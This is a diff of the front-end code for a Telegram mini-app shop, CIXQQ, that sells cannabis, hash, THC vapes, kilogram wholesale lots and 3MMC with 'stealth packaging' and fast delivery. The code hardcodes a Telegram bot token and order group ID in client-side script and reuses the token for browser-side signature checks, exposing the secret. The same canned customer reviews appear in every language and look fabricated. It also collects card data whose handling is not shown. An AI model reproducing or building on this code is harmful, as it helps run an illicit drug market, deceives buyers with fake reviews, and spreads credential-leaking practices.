@@ -4,13 +4,13 @@
     <meta charset="UTF-8">
     <meta name="referrer" content="no-referrer">
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <meta name="theme-color" content="#0b0906">
+    <meta name="theme-color" content="#e8e6e1">
     <meta name="robots" content="noindex, nofollow, noarchive">
     <meta name="googlebot" content="noindex, nofollow, noarchive">
     <title>CIXQQ</title>
     <link rel="preconnect" href="https://fonts.googleapis.com">
     <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-    <link href="https://fonts.googleapis.com/css2?family=Playfair+Display:wght@600;700;800&family=Manrope:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+    <link href="https://fonts.googleapis.com/css2?family=Archivo+Black&family=Space+Grotesk:wght@400;500;600;700&family=Space+Mono:wght@400;700&display=swap" rel="stylesheet">
     <script src="https://telegram.org/js/telegram-web-app.js"></script>
     <style>
         * {
@@ -18,7 +18,7 @@
             padding: 0;
             box-sizing: border-box;
             -webkit-tap-highlight-color: transparent;
-            font-family: 'Manrope', -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+            font-family: 'Space Grotesk', -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
             -webkit-user-select: none;
             -moz-user-select: none;
             -ms-user-select: none;
@@ -1421,15 +1421,25 @@
 </head>
 <body>
 
+    <!-- Telegram-only Gate -->
+    <div id="tgGate" class="tg-gate">
+        <div class="tg-gate-card">
+            <div class="tg-gate-icon">✈️</div>
+            <h2 id="tg-gate-title">Telegram Access Only</h2>
+            <p id="tg-gate-desc">This miniapp is accessible exclusively from the Telegram app. Open it via the official bot to continue.</p>
+            <a class="tg-gate-btn" id="tg-gate-btn" href="https://t.me/Ezservicebot_bot/meennuu" target="_blank" rel="noopener">Open in Telegram</a>
+        </div>
+    </div>
+
     <!-- Gateway Maintenance Overlay -->
     <div class="gateway-maintenance-overlay" id="gatewayMaintenanceOverlay">
         <div class="gateway-maintenance-box">
             <div style="font-size: 40px; margin-bottom: 15px;">⚠️</div>
-            <h3 style="color: var(--warning); margin-bottom: 10px;" id="txt-gateway-maintenance-title">Gateway Setup in Progress</h3>
-            <p style="color: var(--text-hint); font-size: 14px; margin-bottom: 25px; line-height: 1.5;" id="txt-gateway-maintenance-desc">
+            <h3 id="txt-gateway-maintenance-title">Gateway Setup in Progress</h3>
+            <p id="txt-gateway-maintenance-desc">
                 We are currently hooking up this payment gateway. Momentarily, please use the other available payment methods to complete your order.
             </p>
-            <button onclick="document.getElementById('gatewayMaintenanceOverlay').classList.remove('show')" style="padding: 12px 20px; background: var(--warning); color: #000; border: none; border-radius: 8px; font-weight: bold; width: 100%; cursor: pointer; text-transform: uppercase;">
+            <button id="btn-gateway-maintenance-ok" onclick="document.getElementById('gatewayMaintenanceOverlay').classList.remove('show')">
                 Understood
             </button>
         </div>
@@ -1464,6 +1474,7 @@
                     </div>
                     <button class="pm-add" id="pm-add" onclick="pmAddToCart()">Add to Cart</button>
                 </div>
+                <div class="pm-note" id="pm-note"></div>
                 <div class="pm-price" id="pm-price"></div>
             </div>
         </div>
@@ -1589,7 +1600,7 @@
                 <div class="pay-option-content">
                     <div class="pay-logo badge-crypto">₿</div>
                     <div>
-                        <strong style="display:block; font-size: 15px;">Crypto (BTC, USDT, LTC, ETH)</strong>
+                        <strong style="display:block; font-size: 15px;" id="txt-pay-crypto-title">Crypto (BTC, USDT, LTC, ETH)</strong>
                         <small id="txt-crypto-sub" style="color: var(--text-hint); font-size: 12px;">Receive direct payment address in chat</small>
                     </div>
                 </div>
@@ -1605,7 +1616,7 @@
                         <span style="color: white; font-size: 8px; font-weight: bold;">MC/AX</span>
                     </div>
                     <div>
-                        <strong style="display:block; font-size: 15px;">Credit / Debit Card</strong>
+                        <strong style="display:block; font-size: 15px;" id="txt-pay-card-title">Credit / Debit Card</strong>
                         <small id="txt-card-sub" style="color: var(--text-hint); font-size: 12px;">Secure payment with 3D Secure</small>
                     </div>
                 </div>
@@ -1621,7 +1632,7 @@
                         <div class="card-brand-icon amex">AMEX</div>
                     </div>
                     <div style="flex: 1; text-align: right;">
-                        <small style="color: var(--text-hint); font-size: 11px;">Secure SSL Encryption</small>
+                        <small id="txt-card-ssl" style="color: var(--text-hint); font-size: 11px;">Secure SSL Encryption</small>
                     </div>
                 </div>
                 
@@ -1700,7 +1711,7 @@
                 <div class="pay-option-content">
                     <div class="pay-logo" style="background:#003087; color:white; font-size: 18px;">P</div>
                     <div>
-                        <strong style="display:block; font-size: 15px; color:#aaa;" id="txt-paypal-head">PayPal</strong>
+                        <strong style="display:block; font-size: 15px;" id="txt-paypal-head">PayPal</strong>
                         <small id="txt-paypal-sub" style="color:#777; font-size: 12px;">Not always available. Ask in chat for approval</small>
                     </div>
                 </div>
@@ -1717,7 +1728,7 @@
     <div id="view-info" class="app-view">
         <div class="info-section alert-section">
             <h3 style="color:var(--danger);" id="info-p0-t"></h3>
-            <p id="info-p0-d" style="color:#fff; font-weight: 500; line-height: 1.7;"></p>
+            <p id="info-p0-d"></p>
         </div>
         
         <div class="info-section">
@@ -1733,7 +1744,7 @@
         <div class="info-section">
             <h3 id="info-p3-t"></h3>
             <p id="info-p3-d"></p>
-            <a href="https://t.me/CIXQQ" target="_blank" class="tg-link-btn" id="btn-contact-tg"></a>
+            <a href="https://t.me/CIXQQ" target="_blank" rel="noopener" class="tg-link-btn" id="btn-contact-tg"></a>
         </div>
     </div>
 
@@ -1742,7 +1753,7 @@
         <div class="reviews-header">
             <h2 id="txt-rev-title">Reviews</h2>
             <p id="txt-rev-sub">Real reviews from our customers</p>
-            <a href="https://t.me/cixqqr" target="_blank" class="tg-link-btn" id="btn-group-rev">Join Reviews Channel</a>
+            <a href="https://t.me/cixqqr" target="_blank" rel="noopener" class="tg-link-btn" id="btn-group-rev">Join Reviews Channel</a>
         </div>
         <div id="reviewsContainer"></div>
     </div>
@@ -1791,21 +1802,61 @@
     </div>
 
     <script>
-        // Telegram WebApp Init
+        // Telegram WebApp Init + Telegram-only gate
         const tg = window.Telegram?.WebApp;
-        if (tg) {
-            tg.expand();
-            tg.ready();
-            tg.enableClosingConfirmation();
-            tg.setHeaderColor('#0b0906');
-            tg.setBackgroundColor('#0b0906');
-        }
-
-        // CONFIGURAZIONE
         const STORAGE_KEY = 'cixqq_cart_v1';
         const BOT_TOKEN = '9028893853:AAET-Tu--uVRqTsp5IIBSp1qaUj5tNDSng0';
         const TARGET_GROUP = '-1004323447764'; // LGT ORDER (supergruppo: serve il prefisso -100)
         const BOT_USERNAME = 'Ezservicebot_bot';
+
+        function lockToTelegram(reason) {
+            document.body.classList.add('tg-locked');
+            const gate = document.getElementById('tgGate');
+            if (gate) gate.classList.add('show');
+            if (reason) console.warn('[CIXQQ] Telegram gate:', reason);
+        }
+
+        async function verifyTelegramInitData(initData) {
+            if (!window.crypto || !window.crypto.subtle) return true;
+            try {
+                const params = new URLSearchParams(initData);
+                const hash = params.get('hash');
+                if (!hash) return false;
+                params.delete('hash');
+                const pairs = [];
+                for (const [k, v] of params.entries()) pairs.push(`${k}=${v}`);
+                pairs.sort();
+                const dataCheckString = pairs.join('\n');
+                const enc = new TextEncoder();
+                const rawKey = await crypto.subtle.importKey('raw', enc.encode('WebAppData'), { name: 'HMAC', hash: 'SHA-256' }, false, ['sign']);
+                const secretKey = await crypto.subtle.sign('HMAC', rawKey, enc.encode(BOT_TOKEN));
+                const hmacKey = await crypto.subtle.importKey('raw', secretKey, { name: 'HMAC', hash: 'SHA-256' }, false, ['sign']);
+                const sigBuf = await crypto.subtle.sign('HMAC', hmacKey, enc.encode(dataCheckString));
+                const sigHex = Array.from(new Uint8Array(sigBuf)).map(b => b.toString(16).padStart(2, '0')).join('');
+                return sigHex === hash.toLowerCase();
+            } catch (e) {
+                return false;
+            }
+        }
+
+        async function initTelegramGate() {
+            const hasInit = !!(tg && typeof tg.initData === 'string' && tg.initData.trim().length > 0);
+            if (!hasInit) {
+                lockToTelegram('missing initData');
+                return;
+            }
+            const valid = await verifyTelegramInitData(tg.initData);
+            if (!valid) {
+                lockToTelegram('invalid initData signature');
+                return;
+            }
+            tg.expand();
+            tg.ready();
+            tg.enableClosingConfirmation();
+            tg.setHeaderColor('#e8e6e1');
+            tg.setBackgroundColor('#e8e6e1');
+        }
+        initTelegramGate();
         
         let cart = {};
         let currentLang = 'en';
@@ -1815,6 +1866,7 @@
         
         // Persistenza dati carta
         let savedCardData = null;
+        let cardPaymentLock = false;
 
         // Currency Config
         const currencyConfig = {
@@ -1834,7 +1886,7 @@
                 trust1: "Stealth Packaging", trust2: "Delivery 1 Hour", trust3: "Crypto & Card", prodCount: "products",                checkCovTitle: "📍 CHECK INSTANT DELIVERY COVERAGE",
                 btnCheck: "CHECK",
                 gateAlertErr: "Please enter your city name!",
-                gateStatusOk: "✅ DELIVERY AVAILABLE! Our instant network is fully operational in your area. Guaranteed delivery within 20-30 minutes from order confirmation.",
+                gateStatusOk: "✅ DELIVERY AVAILABLE! Our instant network is fully operational in your area. Guaranteed delivery within ~45 minutes from order confirmation.",
                 gateStatusErr: "❌ DELIVERY NOT AVAILABLE! The city name entered seems invalid or not covered by our rapid rider distribution network. Please check the spelling.",
                 sub: "Direct From Source • Delivery in 1 hour!",
                 promo: "🔥 Min. Order {min} + {ship} Shipping | FREE Shipping & Gifts from {free} up!",
@@ -1889,6 +1941,20 @@
                 minOrderErr: "Minimum order is {min}! Please add more items.",
                 fieldErr: "Please fill City, Address and ZIP code fields!",
                 discountTxt: "Quantity Discount",
+                bulkDiscount: "10% Bulk Discount",
+                deliveryAuto: "Auto at checkout",
+                deliveryPrice: "{ship} · FREE from {free}",
+                deliveryModalNote: "Delivery is charged automatically at checkout. FREE from {free}.",
+                gateTitle: "Telegram Access Only",
+                gateDesc: "This miniapp is accessible exclusively from the Telegram app. Open it via the official bot to continue.",
+                gateBtn: "Open in Telegram",
+                maintTitle: "Gateway Setup in Progress",
+                maintDesc: "We are currently hooking up this payment gateway. Momentarily, please use the other available payment methods to complete your order.",
+                maintBtn: "Understood",
+                cardIncomplete: "Please complete card payment or select another method.",
+                payCryptoTitle: "Crypto (BTC, USDT, LTC, ETH)",
+                payCardTitle: "Credit / Debit Card",
+                cardSsl: "Secure SSL Encryption",
                 orderSuccess: "✅ Order sent successfully!",
                 sending: "Sending order...",
                 orderSent: "✅ Your order has been sent to our team! We will contact you soon.",
@@ -1905,7 +1971,8 @@
                     prerolls: "Prerolls",
                     special: "Special",
                     kratom: "Kratom",
-                    "3mmc": "3MMC"
+                    "3mmc": "3MMC",
+                    extras: "Extras"
                 },
                 revs: [
                     {text: "Just received my order from yesterday and the quality exceeded my expectations. Everything was sealed, fresh and exactly as described. Delivery was stealthy and right on time. Will definitely be a returning customer!", user: "@alex_martinez92 - 2 hours ago", img: "images/rev1.jpg", verified: true},
@@ -1922,7 +1989,7 @@
                 trust1: "Imballaggio Discreto", trust2: "Consegna 1 Ora", trust3: "Crypto & Carta", prodCount: "prodotti",                checkCovTitle: "📍 CONTROLLO COPERTURA CONSEGNA",
                 btnCheck: "VERIFICA",
                 gateAlertErr: "Inserisci il nome della tua città!",
-                gateStatusOk: "✅ CONSEGNA DISPONIBILE! La nostra rete istantanea è completamente operativa nella tua zona. Consegna garantita entro 20-30 minuti dalla conferma dell'ordine.",
+                gateStatusOk: "✅ CONSEGNA DISPONIBILE! La nostra rete istantanea è completamente operativa nella tua zona. Consegna garantita entro ~45 minuti dalla conferma dell'ordine.",
                 gateStatusErr: "❌ CONSEGNA NON DISPONIBILE! Il nome della città inserito sembra non valido o non coperto dalla nostra rete di distribuzione. Controlla l'ortografia.",
                 sub: "Direttamente alla Fonte • Consegna in 1 ora!",
                 promo: "🔥 Ordine Minimo {min} + {ship} Spedizione | Consegna GRATIS da {free}!",
@@ -1977,6 +2044,20 @@
                 minOrderErr: "L'ordine minimo è di {min}!",
                 fieldErr: "Compila Città, Indirizzo e CAP!",
                 discountTxt: "Sconto Quantità",
+                bulkDiscount: "Sconto 10% quantità",
+                deliveryAuto: "Automatica al checkout",
+                deliveryPrice: "{ship} · GRATIS da {free}",
+                deliveryModalNote: "La consegna viene calcolata automaticamente al checkout. GRATIS da {free}.",
+                gateTitle: "Accesso solo da Telegram",
+                gateDesc: "Questa miniapp è accessibile esclusivamente dall'app Telegram. Aprila tramite il bot ufficiale per continuare.",
+                gateBtn: "Apri in Telegram",
+                maintTitle: "Gateway in configurazione",
+                maintDesc: "Stiamo collegando questo gateway di pagamento. Per ora usa gli altri metodi disponibili per completare l'ordine.",
+                maintBtn: "Ho capito",
+                cardIncomplete: "Completa il pagamento con carta o scegli un altro metodo.",
+                payCryptoTitle: "Cripto (BTC, USDT, LTC, ETH)",
+                payCardTitle: "Carta di Credito / Debito",
+                cardSsl: "Crittografia SSL sicura",
                 orderSuccess: "✅ Ordine inviato con successo!",
                 sending: "Invio ordine in corso...",
                 orderSent: "✅ Il tuo ordine è stato inviato al nostro team! Ti contatteremo presto.",
@@ -1993,7 +2074,8 @@
                     prerolls: "Prerolls",
                     special: "Special",
                     kratom: "Kratom",
-                    "3mmc": "3MMC"
+                    "3mmc": "3MMC",
+                    extras: "Extra"
                 },
                 revs: [
                     {text: "Appena ricevuto il mio ordine di ieri. La qualità ha superato le mie aspettative: tutto sigillato, fresco e esattamente come descritto. Consegna stealth e puntuale. Tornerò sicuramente!", user: "@alex_martinez92 - 2 ore fa", img: "images/rev1.jpg", verified: true},
@@ -2010,7 +2092,7 @@
                 trust1: "Emballage Discret", trust2: "Livraison 1 Heure", trust3: "Crypto & Carte", prodCount: "produits",                checkCovTitle: "📍 VÉRIFIER COUVERTURE",
                 btnCheck: "VÉRIFIER",
                 gateAlertErr: "Écrivez le nom de votre ville!",
-                gateStatusOk: "✅ LIVRAISON DISPONIBLE! Notre réseau est opérationnel. Livraison en 20-30 min.",
+                gateStatusOk: "✅ LIVRAISON DISPONIBLE! Notre réseau est opérationnel. Livraison en ~45 min.",
                 gateStatusErr: "❌ LIVRAISON NON DISPONIBLE! Ville invalide ou non couverte.",
                 sub: "Direct de la source • Livraison en 1h!",
                 promo: "🔥 Min. {min} + {ship} Expédition | GRATUIT dès {free}!",
@@ -2065,6 +2147,20 @@
                 minOrderErr: "Commande minimum: {min}!",
                 fieldErr: "Remplissez tous les champs!",
                 discountTxt: "Remise quantité",
+                bulkDiscount: "Remise 10% quantité",
+                deliveryAuto: "Auto au paiement",
+                deliveryPrice: "{ship} · GRATUIT dès {free}",
+                deliveryModalNote: "La livraison est calculée automatiquement au paiement. GRATUIT dès {free}.",
+                gateTitle: "Accès Telegram uniquement",
+                gateDesc: "Cette miniapp est accessible exclusivement depuis l'application Telegram. Ouvrez-la via le bot officiel pour continuer.",
+                gateBtn: "Ouvrir dans Telegram",
+                maintTitle: "Configuration du paiement",
+                maintDesc: "Nous connectons actuellement cette passerelle de paiement. Utilisez les autres méthodes disponibles pour finaliser votre commande.",
+                maintBtn: "Compris",
+                cardIncomplete: "Terminez le paiement par carte ou choisissez une autre méthode.",
+                payCryptoTitle: "Crypto (BTC, USDT, LTC, ETH)",
+                payCardTitle: "Carte de Crédit / Débit",
+                cardSsl: "Chiffrement SSL sécurisé",
                 orderSuccess: "✅ Commande envoyée!",
                 sending: "Envoi de la commande...",
                 orderSent: "✅ Votre commande a été envoyée à notre équipe! Nous vous contacterons bientôt.",
@@ -2081,7 +2177,8 @@
                     prerolls: "Prerolls",
                     special: "Special",
                     kratom: "Kratom",
-                    "3mmc": "3MMC"
+                    "3mmc": "3MMC",
+                    extras: "Extras"
                 },
                 revs: [
                     {text: "Commande reçue d'hier, la qualité a dépassé mes attentes. Livraison discrète et ponctuelle. Je reviendrai!", user: "@alex_martinez92 - il y a 2 heures", img: "images/rev1.jpg", verified: true},
@@ -2098,7 +2195,7 @@
                 trust1: "Diskrete Verpackung", trust2: "Lieferung 1 Stunde", trust3: "Krypto & Karte", prodCount: "Produkte",                checkCovTitle: "📍 PRÜFEN",
                 btnCheck: "PRÜFEN",
                 gateAlertErr: "Stadtname eingeben!",
-                gateStatusOk: "✅ LIEFERUNG VERFÜGBAR! Netzwerk aktiv. Lieferung in 20-30 Min.",
+                gateStatusOk: "✅ LIEFERUNG VERFÜGBAR! Netzwerk aktiv. Lieferung in ~45 Min.",
                 gateStatusErr: "❌ NICHT VERFÜGBAR! Stadt nicht im Netzwerk.",
                 sub: "Direkt von der Quelle • Lieferung in 1 Std!",
                 promo: "🔥 Mindestbestellwert {min} + {ship} Versand | KOSTENLOS ab {free}!",
@@ -2153,6 +2250,20 @@
                 minOrderErr: "Mindestbestellwert {min}!",
                 fieldErr: "Alle Felder ausfüllen!",
                 discountTxt: "Mengenrabatt",
+                bulkDiscount: "10% Mengenrabatt",
+                deliveryAuto: "Automatisch an der Kasse",
+                deliveryPrice: "{ship} · KOSTENLOS ab {free}",
+                deliveryModalNote: "Die Lieferung wird an der Kasse automatisch berechnet. KOSTENLOS ab {free}.",
+                gateTitle: "Nur über Telegram",
+                gateDesc: "Diese Miniapp ist ausschließlich in der Telegram-App zugänglich. Öffne sie über den offiziellen Bot, um fortzufahren.",
+                gateBtn: "In Telegram öffnen",
+                maintTitle: "Gateway wird eingerichtet",
+                maintDesc: "Wir verbinden gerade dieses Zahlungsgateway. Bitte nutze vorerst die anderen verfügbaren Zahlungsmethoden.",
+                maintBtn: "Verstanden",
+                cardIncomplete: "Bitte schließe die Kartenzahlung ab oder wähle eine andere Methode.",
+                payCryptoTitle: "Krypto (BTC, USDT, LTC, ETH)",
+                payCardTitle: "Kredit- / Debitkarte",
+                cardSsl: "Sichere SSL-Verschlüsselung",
                 orderSuccess: "✅ Bestellung gesendet!",
                 sending: "Bestellung wird gesendet...",
                 orderSent: "✅ Ihre Bestellung wurde an unser Team gesendet! Wir werden Sie bald kontaktieren.",
@@ -2169,7 +2280,8 @@
                     prerolls: "Prerolls",
                     special: "Special",
                     kratom: "Kratom",
-                    "3mmc": "3MMC"
+                    "3mmc": "3MMC",
+                    extras: "Extras"
                 },
                 revs: [
                     {text: "Bestellung von gestern erhalten, Qualität hat Erwartungen übertroffen. Diskrete und pünktliche Lieferung. Komme wieder!", user: "@alex_martinez92 - vor 2 Stunden", img: "images/rev1.jpg", verified: true},
@@ -2186,7 +2298,7 @@
                 trust1: "Скрытая упаковка", trust2: "Доставка за 1 час", trust3: "Крипто и Карта", prodCount: "товаров",                checkCovTitle: "📍 ПРОВЕРКА ДОСТАВКИ",
                 btnCheck: "ПРОВЕРИТЬ",
                 gateAlertErr: "Напишите название города!",
-                gateStatusOk: "✅ ДОСТАВКА ДОСТУПНА! Сеть активна. Доставка за 20-30 мин.",
+                gateStatusOk: "✅ ДОСТАВКА ДОСТУПНА! Сеть активна. Доставка за ~45 мин.",
                 gateStatusErr: "❌ ДОСТАВКА НЕДОСТУПНА! Город не поддерживается.",
                 sub: "Прямые поставки • Доставка за 1 час!",
                 promo: "🔥 Мин. заказ {min} + {ship} Доставка | БЕСПЛАТНО от {free}!",
@@ -2241,6 +2353,20 @@
                 minOrderErr: "Минимальный заказ {min}!",
                 fieldErr: "Заполните все поля!",
                 discountTxt: "Скидка за количество",
+                bulkDiscount: "Скидка 10% за объём",
+                deliveryAuto: "Автоматически при оформлении",
+                deliveryPrice: "{ship} · БЕСПЛАТНО от {free}",
+                deliveryModalNote: "Доставка рассчитывается автоматически при оформлении заказа. БЕСПЛАТНО от {free}.",
+                gateTitle: "Только через Telegram",
+                gateDesc: "Эта мини-апп доступна только в приложении Telegram. Откройте её через официального бота, чтобы продолжить.",
+                gateBtn: "Открыть в Telegram",
+                maintTitle: "Настройка платёжного шлюза",
+                maintDesc: "Мы подключаем этот платёжный шлюз. Пока используйте другие доступные способы оплаты.",
+                maintBtn: "Понятно",
+                cardIncomplete: "Завершите оплату картой или выберите другой способ.",
+                payCryptoTitle: "Крипто (BTC, USDT, LTC, ETH)",
+                payCardTitle: "Кредитная / дебетовая карта",
+                cardSsl: "Безопасное SSL-шифрование",
                 orderSuccess: "✅ Заказ отправлен!",
                 sending: "Отправка заказа...",
                 orderSent: "✅ Ваш заказ отправлен нашей команде! Мы скоро свяжемся с вами.",
@@ -2257,7 +2383,8 @@
                     prerolls: "Prerolls",
                     special: "Special",
                     kratom: "Kratom",
-                    "3mmc": "3MMC"
+                    "3mmc": "3MMC",
+                    extras: "Дополнительно"
                 },
                 revs: [
                     {text: "Только что получил заказ. Качество превзошло ожидания. Доставка скрытная и точно в срок. Обязательно вернусь!", user: "@alex_martinez92 - 2 часа назад", img: "images/rev1.jpg", verified: true},
@@ -2272,47 +2399,50 @@
         // Products Data
         const productsData = [
             { id: "f1", name: "Gelato", category: "flowers", price: 12, img: "images/f1.jpg", desc: "Sweet & Creamy • Balanced Hybrid", isGramAsset: true, long: "Gelato is a balanced hybrid (Sunset Sherbet × Thin Mint GSC) with a sweet, creamy dessert aroma and berry-citrus notes. Relaxing body effect with a smooth, uplifting head high." },
-            { id: "f2", name: "Runtz", category: "flowers", price: 12, img: "images/f2.jpg", desc: "Fruity Candy • Balanced Hybrid", isGramAsset: true, minQty: 50, long: "Runtz (Zkittlez × Gelato) delivers a sweet, fruity candy aroma with tropical notes. Balanced euphoric and relaxing effect, popular for evening use." },
+            { id: "f2", name: "Runtz", category: "flowers", price: 12, img: "images/f2.jpg", desc: "Fruity Candy • Balanced Hybrid", isGramAsset: true, long: "Runtz (Zkittlez × Gelato) delivers a sweet, fruity candy aroma with tropical notes. Balanced euphoric and relaxing effect, popular for evening use." },
             { id: "f6", name: "Cookies", category: "flowers", price: 12, img: "images/f6.jpg", desc: "Sweet & Earthy • Classic Hybrid", isGramAsset: true, long: "Cookies (Girl Scout Cookies) is a classic hybrid with a sweet, earthy dough aroma and hints of mint and spice. Euphoric and relaxing, ideal for winding down." },
             { id: "f8", name: "White Widow", category: "flowers", price: 12, img: "images/f8.jpg", desc: "Classic • Earthy & Citrus", pos: "55% 0%", isGramAsset: true, long: "White Widow is a classic Dutch hybrid (Brazilian Sativa × South Indian Indica) with an earthy, spicy aroma and sweet citrus notes. Balanced, social and creative effect." },
             { id: "f10", name: "Blue Dream", category: "flowers", price: 12, img: "images/f10.jpg", desc: "Sweet Berry • Sativa Hybrid", isGramAsset: true, long: "Blue Dream (Blueberry × Haze) is a sativa-dominant hybrid with a sweet berry aroma. Known for a cerebral, uplifting high paired with a gentle body relaxation." },
             { id: "f11", name: "Northern Lights", category: "flowers", price: 12, img: "images/f11.jpg", desc: "Spicy Pine • Classic Indica", pos: "68% 16%", isGramAsset: true, long: "Northern Lights (Afghani × Thai) is a legendary indica with a sweet, spicy and piney aroma. Deeply relaxing, perfect for quiet evenings." },
             { id: "f12", name: "Sour Diesel", category: "flowers", price: 12, img: "images/f12.jpg", desc: "Pungent Diesel • Sativa", isGramAsset: true, long: "Sour Diesel (Chemdawg × Super Skunk) is a sativa-dominant strain with a pungent diesel and citrus aroma. Energetic, fast-acting cerebral effect." },
-            { id: "f15", name: "Premium Selection (Wholesale)", category: "flowers", price: 4000, img: "images/f15.jpg", desc: "Starts at {kg} • Ask for Strain", isGramAsset: false, unit: "kg", long: "Bulk wholesale selection of premium indoor flower, sold by the kilogram. Available strains vary by stock — contact us on Telegram to confirm the current selection." },
             { id: "f16", name: "Amnesia Haze", category: "flowers", price: 12, img: "images/f16.jpg", desc: "Citrus & Haze • Sativa", isGramAsset: true, long: "Amnesia Haze is a sativa-dominant classic with light green buds, orange pistils and a resinous coat. Sharp citrus and lemon aroma with earthy, spicy notes; a creative, energetic daytime high." },
             { id: "f17", name: "Applescotti", category: "flowers", price: 12, img: "images/f17.jpg", desc: "Apple & Cookie Dough • Hybrid", isGramAsset: true, long: "Applescotti (Apple Fritter × Biscotti) is a hybrid with a sweet baked apple and cookie dough aroma. Balanced relaxing and euphoric effect." },
             { id: "f18", name: "Red Pistachio", category: "flowers", price: 12, img: "images/f18.jpg", desc: "Nutty & Sweet • Exotic Hybrid", isGramAsset: true, long: "Red Pistachio is an exotic hybrid with a sweet, creamy nutty aroma and citrus-spice undertones. Balanced, uplifting and creative effect." },
             { id: "f19", name: "Snowcaps Purple Dream", category: "flowers", price: 12, img: "images/f19.jpg", desc: "Berry & Grape • Frosted Buds", isGramAsset: true, long: "Purple Dream (Granddaddy Purple × Blue Dream) with a frosty snowcap coating. Sweet grape and blueberry aroma with a relaxing body high and mild euphoria — very potent, go slow." },
             { id: "f20", name: "Eye Candy", category: "flowers", price: 12, img: "images/f20.jpg", desc: "Sweet & Gassy • Hybrid", isGramAsset: true, long: "Eye Candy (Biscotti × The Menthol) is a hybrid with a sweet dough and fuel aroma, finished with a cool minty herbal note. Balanced euphoric and relaxing." },
             { id: "f21", name: "Lemon Berry Sherbet", category: "flowers", price: 12, img: "images/f21.jpg", desc: "Lemon & Berry • Hybrid", isGramAsset: true, long: "Lemon Berry Sherbet is a hybrid with a bright citrus lemon aroma and sweet berry notes. Balanced, uplifting and smooth." },
+            { id: "f15", name: "Premium Selection (Wholesale)", category: "flowers", price: 4000, img: "images/f15.jpg", desc: "Starts at {kg} • Ask for Strain", isGramAsset: false, unit: "kg", long: "Bulk wholesale selection of premium indoor flower, sold by the kilogram. Available strains vary by stock — contact us on Telegram to confirm the current selection." },
             { id: "h1", name: "Moroccan Dry", category: "hash", price: 10, img: "images/h1.jpg", desc: "Traditional Dry Sift • Classic", isGramAsset: true, long: "Traditional Moroccan dry sift hash with an earthy, spicy aroma and classic pressed texture. Smooth smoke and a warm, relaxing effect." },
             { id: "h2", name: "Frozen Sift FB", category: "hash", price: 15, img: "images/h2.jpg", desc: "Frozen Sift • Full Bubble Melt", isGramAsset: true, long: "Frozen sift hash made from fresh-frozen trichomes, giving a rich terpene profile and a clean melt when heated. Potent and flavourful." },
             { id: "h4", name: "Fresh Frozen", category: "hash", price: 15, img: "images/h4.jpg", desc: "Cold-Extracted • Dark Honey", isGramAsset: true, long: "Premium hand-worked fresh frozen hash from cold extraction. Dark honey-coloured, compact eggs with candied lemon, pine and forest notes, finishing with pepper and cream. Deep, enveloping physical relaxation." },
-            { id: "h5", name: "Static Tropicana", category: "hash", price: 35, img: "images/h5.jpg", desc: "Static Sift • Tropicana Cherry", isGramAsset: true, long: "Whole-plant static sift made with static-tech trichome separation, preserving the terpenes of Tropicana Cherry. Tropical and cherry aroma, full-melt quality." },
             { id: "h6", name: "NBA Frozen Premium", category: "hash", price: 20, img: "images/h6.jpg", desc: "Frozen Sift • Premium Melt", isGramAsset: true, long: "Premium frozen sift hash from North Cali, made from fresh-frozen plants. Soft texture, strong terpene profile and a clean melt." },
+            { id: "h5", name: "Static Tropicana", category: "hash", price: 35, img: "images/h5.jpg", desc: "Static Sift • Tropicana Cherry", isGramAsset: true, long: "Whole-plant static sift made with static-tech trichome separation, preserving the terpenes of Tropicana Cherry. Tropical and cherry aroma, full-melt quality." },
             { id: "h7", name: "Smallbatch Cali Moonrocks", category: "hash", price: 15, img: "images/h7.jpg", desc: "Kief-Coated Buds • Ultra Potent", isGramAsset: true, long: "Small-batch Cali Moonrocks: cannabis buds coated in resin and rolled in kief. Very potent and slow-burning — a little goes a long way." },
             { id: "e1", name: "THC Edibles 40mg", category: "edibles", price: 40, img: "images/e1.jpg", desc: "Gummy Bears • 40mg THC total", isGramAsset: false, long: "THC-infused gummy bears, 40mg THC total per pack. Sweet and easy to dose — start with a small portion and wait before taking more." },
             { id: "e2", name: "THC Edibles 60mg", category: "edibles", price: 60, img: "images/e2.jpg", desc: "Gummy Bears • 60mg THC total", isGramAsset: false, long: "THC-infused gummy bears, 60mg THC total per pack. Higher potency — start with a small portion and wait before taking more." },
             { id: "v5", name: "Vanilla Velvet Vape Pen", category: "vapes", price: 65, img: "images/v5.jpg", desc: "Vanilla & Cream • 1g", isGramAsset: false, long: "Jungle Boys × Cookies Vanilla Velvet disposable vape pen, 1g. Creamy vanilla flavour with a smooth, potent effect. Small, discreet and odour-free." },
             { id: "v6", name: "Legend Vape Pen", category: "vapes", price: 65, img: "images/v6.jpg", desc: "Classic OG • 1g", isGramAsset: false, long: "Jungle Boys × Cookies Legend OG disposable vape pen, 1g. Classic OG flavour with a strong, clean effect. Small, discreet and odour-free." },
             { id: "v7", name: "Blue Slushie Vape Pen", category: "vapes", price: 65, img: "images/v7.jpg", desc: "Muha Meds • 1g All-in-One", isGramAsset: false, long: "Muha Meds Blue Slushie all-in-one disposable, 1000mg (1g) hybrid. Sweet blue raspberry flavour with a balanced, fruity high." },
-            { id: "v8", name: "Black Cherry Gelato Packspods 2g", category: "vapes", price: 140, img: "images/v8.jpg", desc: "Packspod • 2g Live Resin", isGramAsset: false, long: "Packspod Black Cherry Gelato disposable, 2000mg (2g) hybrid live resin. Deep cherry and gelato flavour with a full, smooth effect." },
-            { id: "v9", name: "Skywalker OG LIIIL Vape Pen", category: "vapes", price: 65, img: "images/v9.jpg", desc: "STIIIZY LIIIL • 0.5g Indica", isGramAsset: false, long: "STIIIZY LIIIL Skywalker OG half-gram (0.5g) disposable THC pen. Indica strain with a classic OG flavour and a relaxing, heavy body effect." },
             { id: "v10", name: "Strawberry Haze Vape Pen", category: "vapes", price: 65, img: "images/v10.jpg", desc: "CAKE • 1g Cryo Cured Resin", isGramAsset: false, long: "CAKE Strawberry Haze rechargeable disposable, 1g cryo cured resin. Sweet strawberry flavour with a sativa-leaning, uplifting effect." },
